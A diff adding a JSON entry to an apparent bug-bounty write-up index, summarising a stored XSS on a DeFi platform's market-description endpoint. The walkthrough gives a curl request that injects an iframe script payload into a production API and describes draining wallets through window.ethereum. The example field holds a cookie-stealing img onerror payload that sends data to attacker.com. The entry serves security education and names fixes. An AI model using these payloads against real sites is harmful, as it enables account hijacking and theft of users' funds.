@@ -1,5 +1,47 @@
 [
   {
+    "id": "3f9a95a03ea5",
+    "title": "How I Found a Critical Stored XSS on Royco, Proved On-Chain Fund Theft, and Got $0 After 4 Months…",
+    "url": "https://medium.com/@w0lf3ense/how-i-found-a-critical-stored-xss-on-royco-proved-on-chain-fund-theft-and-got-0-after-4-months-0369d03bdc64",
+    "source": {
+      "slug": "medium-tag-bug-bounty",
+      "name": "Medium — #bug-bounty"
+    },
+    "authors": [
+      "Wlfense"
+    ],
+    "program": null,
+    "platform_slug": "self-disclosed",
+    "bounty_raw": null,
+    "published_at": "2026-11-30T00:29:40.000Z",
+    "added_at": "2026-11-30T00:51:56.203Z",
+    "categories": [
+      "xss",
+      "access-control",
+      "business-logic"
+    ],
+    "severity": "critical",
+    "difficulty": "beginner",
+    "summary_en": "An unauthenticated API endpoint allowed attackers to inject malicious scripts into DeFi market pages, enabling automatic theft of funds from users' connected crypto wallets.",
+    "summary_ar": null,
+    "lesson": {
+      "cause": "The vulnerability stemmed from three critical failures: an API endpoint that allowed anyone to write data without logging in (no authentication), a lack of ownership checks allowing attackers to modify any market's description, and a frontend that rendered raw HTML from user input without cleaning it (no sanitization). Additionally, the site lacked a Content Security Policy (CSP)— a security rulebook for browsers—to block unauthorized scripts.",
+      "walkthrough": "RECON\n1. The researcher identified a DeFi (Decentralized Finance) platform, Royco, which allows users to create and browse financial markets.\n2. They discovered a specific web address called an endpoint (a location where a server receives requests) used to create market descriptions:\nPOST https://app.royco.org/api/v1/market/create\nWhy: This endpoint was found to be public and required no login or proof of identity (authentication).\n\nDISCOVERY\n3. The researcher noted that the market ID was derived from a public transaction hash (txHash), which is a visible record on the blockchain.\n4. They found that the server used a 'first-writer-wins' logic, meaning once a description was written for a market ID, it could never be changed, even by the real owner.\n5. They observed that the frontend used a tool called 'rehype-raw' to display descriptions, which allows raw HTML (the language used to build web pages) to be rendered directly in the browser.\n\nEXPLOITATION\n6. The researcher crafted a malicious request using 'curl' (a command-line tool for sending data to servers) to inject a script into a market they did not own.\n7. They used an 'iframe' (a window inside a page) with a 'srcdoc' attribute to hide a script tag.\ncurl -s -X POST \"https://app.royco.org/api/v1/market/create\" -H \"Content-Type: application/json\" --data '{\"chainId\": 11155111, \"marketType\": 0, \"name\": \"Exploit\", \"txHash\": \"<PUBLIC_TX_HASH>\", \"description\": \"<iframe srcdoc=\\\"<script>alert(document.domain)</script>\\\"></iframe>\"}'\nWhy: The server accepted this data without checking if the sender was the market owner, and the 'iframe' payload bypassed basic filters to execute JavaScript (a programming language for browsers).\n\nIMPACT\n8. When a victim visits the poisoned market page, the script runs automatically in the context of the trusted site (the origin).\n9. The script accesses 'window.ethereum', a standard way for websites to talk to crypto wallets like MetaMask.\n10. The script automatically triggers a transaction request to send funds to the attacker's address.\n11. The victim sees a pop-up from their wallet saying 'Request from app.royco.org'. Because they trust the site, they are likely to click 'Confirm', resulting in the theft of their funds.",
+      "example": "Imagine a fictional site 'target.example' where users can create profiles. The site has an endpoint 'POST /api/update_bio' that takes a 'user_id' and a 'bio' string. If the site doesn't check if you are the owner of 'user_id', you can send a request like: \n\nPOST /api/update_bio\n{\"user_id\": \"123\", \"bio\": \"<img src=x onerror='fetch(\\\"https://attacker.com/steal?cookie=\\\" + document.cookie)'>\"}\n\nWhen user 123 views their profile, the 'img' tag fails to load (because 'x' is not a real image), which triggers the 'onerror' event. This runs the JavaScript code to steal the user's 'cookie' (a small file used to keep you logged in) and sends it to the attacker's server. This works because the site failed to verify the user's identity and failed to strip out dangerous HTML tags from the bio field.",
+      "takeaway": "When hunting for bugs, always look for 'unauthenticated' write actions—places where you can send data to a server without being logged in. Check if you can modify data belonging to other users by changing an ID number or hash. Always test if a site allows HTML tags like <script>, <iframe>, or <img> in text fields. A key signal is the absence of a 'Content-Security-Policy' header in the site's response, which usually means the browser has no instructions to stop your injected scripts.",
+      "fix": "To fix this, the developers must: 1. Require a valid login (authentication) and verify that the user owns the market they are trying to describe (authorization). 2. Use a sanitization library like 'DOMPurify' on the server-side to strip all dangerous HTML and scripts from the description before saving it. 3. Implement a strict Content Security Policy (CSP) header that prevents the execution of inline scripts and only allows scripts from trusted sources. \n\nExample of a fixed rendering logic in React:\nimport DOMPurify from 'dompurify';\nconst cleanHTML = DOMPurify.sanitize(userProvidedDescription);\nreturn <div dangerouslySetInnerHTML={{ __html: cleanHTML }} />;",
+      "cause_ar": null,
+      "walkthrough_ar": null,
+      "example_ar": null,
+      "takeaway_ar": null,
+      "fix_ar": null
+    },
+    "excerpt": "I found a **Stored Cross-Site Scripting** vulnerability on Royco’s production frontend (`app.royco.org`) that allowed **unauthenticated attackers** to permanently inject JavaScript into any market page. The script ran in the application's trusted origin, accessed connected wallets via `window.ethereum`, and initiated real on-chain fund transfers — all without the victim clicking anything on the page. I reported it through Immunefi. Royco closed it as “out of scope” on a domain technicality. I requested mediation. I provided every piece of evidence Immunefi asked for — same day, every time. I w",
+    "ai_generated": true,
+    "engagement": null,
+    "score": 60
+  },
+  {
     "id": "b2b718161544",
     "title": "XSS via <base> Tag Injection — Bypassing Imperva WAF",
     "url": "https://medium.com/@sojitrahiren0/xss-via-base-tag-injection-bypassing-imperva-waf-b348a5226787",
